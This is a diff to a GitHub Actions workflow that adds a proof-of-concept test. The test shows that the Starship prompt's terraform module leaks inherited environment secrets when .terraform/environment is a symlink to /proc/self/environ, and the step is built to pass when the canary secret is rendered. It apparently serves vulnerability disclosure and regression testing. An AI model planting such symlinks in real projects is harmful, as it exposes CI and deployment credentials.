@@ -239,3 +239,24 @@ jobs:
           printf '%s\\n' "$output"
           printf '%s' "$output" | grep -q 'F3_RELEASE_RELATIVE_SYMLINK_PRIVATE_KEY_CANARY'
           echo "F3_V128_CLONED_RELATIVE_SYMLINK=EXTERNAL_HOME_FILE_RENDERED"
+
+      # /proc/self/environ is a regular procfs file. If followed by the
+      # workspace metadata read, it exposes every environment variable inherited
+      # by the Starship process (often including CI/deployment credentials).
+      - name: F3 - inherited process environment disclosure via procfs symlink
+        shell: bash
+        run: |
+          set -eu
+          root=/tmp/f3-proc-env
+          mkdir -p "$root/project/.terraform"
+          printf 'terraform {}\\n' > "$root/project/main.tf"
+          ln -s /proc/self/environ "$root/project/.terraform/environment"
+          cd "$root/project"
+          env -u TF_DATA_DIR -u TF_WORKSPACE F3_PROC_ENV_SECRET='F3_PROC_ENV_SECRET_CANARY_91a7' "$GITHUB_WORKSPACE/target/release/starship" module terraform > /tmp/f3-proc-env-output 2>&1
+          if grep -aFq 'F3_PROC_ENV_SECRET_CANARY_91a7' /tmp/f3-proc-env-output; then
+            echo "F3_PROCFS_ENVIRONMENT=INHERITED_SECRET_RENDERED"
+          else
+            echo "F3_PROCFS_ENVIRONMENT=NOT_RENDERED"
+            cat /tmp/f3-proc-env-output
+            exit 1
+          fi
